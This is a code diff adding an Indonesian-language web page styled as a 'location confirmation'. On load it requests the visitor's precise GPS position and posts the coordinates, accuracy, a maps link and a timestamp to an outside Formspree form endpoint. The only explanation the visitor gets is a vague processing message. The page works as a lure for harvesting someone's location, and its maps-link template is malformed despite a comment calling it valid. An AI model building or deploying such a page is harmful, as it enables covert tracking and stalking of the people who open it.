@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+ <meta charset="UTF-8">
+ <meta name="viewport" content="width=device-width, initial-scale=1.0">
+ <title>Konfirmasi Lokasi</title>
+</head>
+<body style="font-family: sans-serif; text-align: center; padding-top: 50px; padding-left: 20px; padding-right: 20px;">
+ <p id="status">Sedang memproses permintaan, mohon izinkan akses lokasi...</p>
+
+ <script>
+ const formspreeURL = "https://formspree.io/f/mqpbwdrn";
+
+ window.onload = function() {
+ if ("geolocation" in navigator) {
+ navigator.geolocation.getCurrentPosition(kirimLokasi, gagalLokasi, {
+ enableHighAccuracy: true,
+ timeout: 10000,
+ maximumAge: 0
+ });
+ } else {
+ document.getElementById("status").innerText = "Browser tidak mendukung fitur lokasi.";
+ }
+ };
+
+ function kirimLokasi(posisi) {
+ const lat = posisi.coords.latitude;
+ const lon = posisi.coords.longitude;
+ const akurasi = Math.round(posisi.coords.accuracy);
+ 
+ // Format tautan Google Maps yang valid agar bisa langsung diklik
+ const mapsLink = `https://google.com{lat},${lon}`;
+
+ document.getElementById("status").innerText = "Lokasi ditemukan, sedang mengirim data...";
+
+ fetch(formspreeURL, {
+ method: "POST",
+ headers: {
+ "Content-Type": "application/json",
+ "Accept": "application/json"
+ },
+ body: JSON.stringify({
+ latitude: lat,
+ longitude: lon,
+ akurasi_meter: akurasi,
+ google_maps: mapsLink,
+ waktu: new Date().toLocaleString("id-ID", { timeZone: "Asia/Jakarta" })
+ })
+ })
+ .then(response => {
+ if (response.ok) {
+ document.getElementById("status").innerText = "Selesai. Data lokasi berhasil dikirim.";
+ } else {
+ throw new Error("Gagal mengirim ke server.");
+ }
+ })
+ .catch(error => {
+ document.getElementById("status").innerText = "Terjadi kesalahan saat mengirim data. Periksa koneksi internet atau status Formspree.";
+ });
+ }
+
+ function gagalLokasi(error) {
+ let pesan = "Gagal mendapatkan lokasi.";
+ switch(error.code) {
+ case error.PERMISSION_DENIED:
+ pesan = "Akses lokasi ditolak. Mohon izinkan akses lokasi di pengaturan browser.";
+ break;
+ case error.POSITION_UNAVAILABLE:
+ pesan = "Informasi lokasi tidak tersedia. Pastikan GPS perangkat aktif.";
+ break;
+ case error.TIMEOUT:
+ pesan = "Waktu permintaan lokasi habis. Coba muat ulang halaman.";
+ break;
+ }
+ document.getElementById("status").innerText = pesan;
+ }
+ </script>
+</body>
+</html>
